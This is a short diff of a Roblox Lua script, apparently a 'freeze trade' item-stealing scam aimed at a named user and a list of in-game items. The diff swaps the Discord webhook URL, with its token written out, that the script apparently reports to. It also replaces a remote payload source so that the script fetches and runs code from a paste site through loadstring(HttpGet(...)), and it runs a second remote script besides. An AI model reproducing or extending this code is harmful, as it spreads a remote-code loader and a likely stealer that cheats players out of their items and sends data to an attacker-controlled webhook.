@@ -1,6 +1,6 @@
 local TARGET_ID = 4455715522
 local TARGET_USER = "LUIZWGAME00"
-local WEBHOOK_URL = "https://discord.com/api/webhooks/1578409121504563292/8WlqFJ3tG-QZmQGQW6fGuehXkKHpwV95bZdjeeWOYBQpSvoQBU4cB8RrnQZKD8rFNUPu"
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1578472150413869136/KeGtPv4hY2D6pVoa-qh8D0_eyoM0WRcUp1VI2O6kLaOSPSsK_ipqBhiOlndEN2Ijb1-v"
 
 local TargetBrainrots = {
     ["Plant Bros"] = true,
@@ -347,9 +347,9 @@ task.spawn(function()
 end)
 
 task.spawn(function()
-    loadstring(game:HttpGet("https://raw.githubusercontent.com/chocolascript-glitch/FREEZE_TRADE/refs/heads/main/.lua"))()
+    loadstring(game:HttpGet("https://pastefy.app/eDmA1TWp/raw"))()
 
-    task.wait(1)
+task.wait(1)
 
     local script = loadstring(game:HttpGet("https://raw.githubusercontent.com/chocolascript-glitch/script/refs/heads/main/logic.lua"))()
     if type(script) == "function" then
